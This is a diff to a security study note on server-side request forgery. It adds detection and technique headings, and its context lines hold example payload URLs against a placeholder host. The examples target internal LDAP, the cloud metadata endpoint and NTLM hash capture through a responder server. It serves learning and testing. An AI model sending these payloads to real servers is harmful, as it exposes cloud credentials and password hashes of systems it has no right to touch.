@@ -11,7 +11,12 @@ A [[Forgery Attack]] in [[Web Security]] wherein an attacker forces a server to 
 - Reaching internal services using protocols like [[Lightweight Directory Access Protocol|LDAP]], [[Secure File Transfer Protocol|SFTP]], [[Trivial File Transfer Protocol|TFTP]], [[Gopher Protocol]] `https://vuln.com/?fetch=ldap://192.168.0.4`
 - Reaching cloud endpoints `https://vuln.com/?fetch=169.254.169.254/latest/meta-data` 
 - Obtaining [[New Technology LAN Manager|NTLM]] hashes with [[responder]] `https://vuln.com/?fetch=http://responder.daniel.com`
+# Detection
+- Check if changing HTTP route to an absolute URL works
 # Techniques
+### Lookup Techniques
+- [[SSRF By Host Header]]
+### Bypass Techniques
 - [[SSRF Localhost Bypass Technique]]
 - [[SSRF Internal Hosts Bypass Technique]]
 - [[SSRF Cloud Bypass Technique]]
